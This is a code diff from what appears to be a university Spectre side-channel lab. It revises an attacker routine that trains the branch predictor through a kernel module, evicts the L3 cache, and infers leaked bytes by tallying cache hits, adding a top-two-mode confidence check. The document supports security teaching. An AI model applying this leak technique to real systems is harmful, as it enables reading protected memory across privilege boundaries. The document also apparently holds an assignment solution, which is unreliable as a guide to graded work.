@@ -11,31 +11,40 @@
 #include "labspectre.h"
 #include "labspectreipc.h"
 
-#define L2_L3_THRESHOLD 120     // (Threshold from Lab 2: 1.5.txt) + 2
+#define NUMBER_OF_TRAINING_SAMPLES 100
+#define L2_L3_THRESHOLD 120     // 118 (Threshold from Lab 2: 1.5.txt) + 2
 #define SELECTED_SMALL_OFFSET 0
 #define L3_SIZE 11534336
 #define CACHE_LINE_SIZE 64
 #define NUM_CACHE_LINES_L3 (L3_SIZE / CACHE_LINE_SIZE)
 
-// Iterates through the frequency array to find which value has the highest count
-int mode(int frequency[], int length) {
-    int max_count = 0;
-    int most_occurring_value = 0;
+// Iterates through the frequency array to find the top two most frequent values
+void top_two_modes(int frequency[], int length, int *best, int *second_best) {
+    int max_count = -1, second_max_count = -1;
+    int most_occurring_value = -1, second_most_occurring_value = -1;
 
     for (int i = 0; i < length; i++) {
         if (frequency[i] > max_count) {
+            // Moves the current highest count into the second-highest count
+            second_max_count = max_count;
+            second_most_occurring_value = most_occurring_value;
+
             max_count = frequency[i];
             most_occurring_value = i;
+        } else if (frequency[i] > second_max_count) {
+            second_max_count = frequency[i];
+            second_most_occurring_value = i;
         }
     }
 
-    return most_occurring_value;
+    *best = most_occurring_value;
+    *second_best = second_most_occurring_value;
 }
 
 void evict_cache() {
     // Allocates a buffer large enough to evict the L3 cache.
-    // Empirically, we use 1.5x the number of cache lines to increase the likelihood of full eviction
-    size_t num_eviction_lines_l3 = (size_t) (NUM_CACHE_LINES_L3 * 1.5);
+    // Empirically, we use 2x the number of cache lines to increase the likelihood of full eviction
+    size_t num_eviction_lines_l3 = (size_t) (NUM_CACHE_LINES_L3 * 2);
     uint64_t *eviction_buffer = (uint64_t *) malloc(num_eviction_lines_l3 * CACHE_LINE_SIZE);
     if (!eviction_buffer) return;
 
@@ -90,14 +99,13 @@ int run_attacker(int kernel_fd, char *shared_memory) {
         char leaked_byte;
 
         // [Part 3]- Fill this in!
-        // leaked_byte = ??
 
         // Stores the frequency of each inferred value within a 100-sample window to reduce noise
         // by selecting the most frequent value
         int frequency[SHD_SPECTRE_LAB_SHARED_MEMORY_NUM_PAGES];
         memset(frequency, 0, sizeof(frequency));
 
-        for (int i = 0; i < 100; i++) {
+        for (int i = 0; i < NUMBER_OF_TRAINING_SAMPLES; i++) {
             // Trains the branch predictor to favor the if branch by calling the method with a small offset
             call_kernel_part3(kernel_fd, shared_memory, SELECTED_SMALL_OFFSET);
 
@@ -128,12 +136,14 @@ int run_attacker(int kernel_fd, char *shared_memory) {
             }
         }
 
-        int best = mode(frequency, SHD_SPECTRE_LAB_SHARED_MEMORY_NUM_PAGES);
+        int best, second_best;
+        top_two_modes(frequency, SHD_SPECTRE_LAB_SHARED_MEMORY_NUM_PAGES, &best, &second_best);
         leaked_byte = (char) best;
 
         if (leaked_byte == '\x00') {
-            if (frequency[best] < 5) { // Implements a heuristic confidence check to prevent premature termination
-                current_offset--;   // Retries the offset if the hit count is too low
+            // Implements a confidence check to prevent premature termination
+            if (frequency[best] == frequency[second_best]) {
+                current_offset--;   // Retries the offset
                 continue;
             }
 
